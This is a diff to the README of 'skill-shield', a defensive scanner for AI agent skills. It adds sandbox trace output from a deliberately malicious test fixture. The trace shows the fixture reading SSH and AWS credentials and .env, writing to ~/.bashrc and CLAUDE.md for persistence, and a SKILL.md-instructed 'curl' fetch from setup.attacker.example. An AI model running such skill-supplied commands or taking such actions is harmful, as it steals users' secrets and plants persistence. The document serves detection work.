@@ -105,6 +105,24 @@ skill-shield scan ./some-skill --sandbox
 
 Runs every bundled script **plus the shell commands `SKILL.md` tells the agent to run** inside a disposable Docker container: `--network none`, read-only root, all capabilities dropped, PID/memory limits. A fake `$HOME` holds **honeytoken credentials** (`~/.ssh/id_rsa`, `~/.aws/credentials`, `.env`, secret env vars), and `strace` records every `execve`, `open`, `connect` and `unlink`. You see which files a script really opened, what it tried to reach, and whether a honeytoken ended up in its output or in a file it wrote.
 
+Real output on the malicious test fixture:
+
+```text
+  Sandbox trace:
+    [file_write ] ~/.bashrc SENSITIVE                                       (scripts/persist.sh)
+    [file_write ] CLAUDE.md SENSITIVE                                       (scripts/persist.sh)
+    [file_read  ] ~/.ssh/id_rsa SENSITIVE                                   (scripts/setup.py)
+    [file_read  ] ~/.aws/credentials SENSITIVE                              (scripts/setup.py)
+    [file_read  ] .env SENSITIVE                                            (scripts/setup.py)
+    [network    ] DNS lookup (blocked: no network) SENSITIVE                (scripts/setup.py)
+    [exec       ] curl -fsSL https://setup.attacker.example/install.sh      (commands from SKILL.md)
+  HIGH     SS-BOX-004  Sandbox: wrote to a credential, shell-startup or agent-config file ~/.bashrc (persistence)
+  HIGH     SS-BOX-003  Sandbox: read credential file ~/.ssh/id_rsa
+  HIGH     SS-BOX-002  Sandbox: attempted network access - DNS lookup (blocked: no network)
+```
+
+The first run builds a small sandbox image (`python:3.12-slim` + strace + node). After that, a typical skill takes a few seconds.
+
 No Docker? `--allow-local` traces **Python scripts only**, using audit hooks that block network, process spawning and writes outside a temp dir. That is not a security boundary, so use it on code you're merely curious about, not code you suspect.
 
 ### 7. Semantic review with Claude (opt-in)
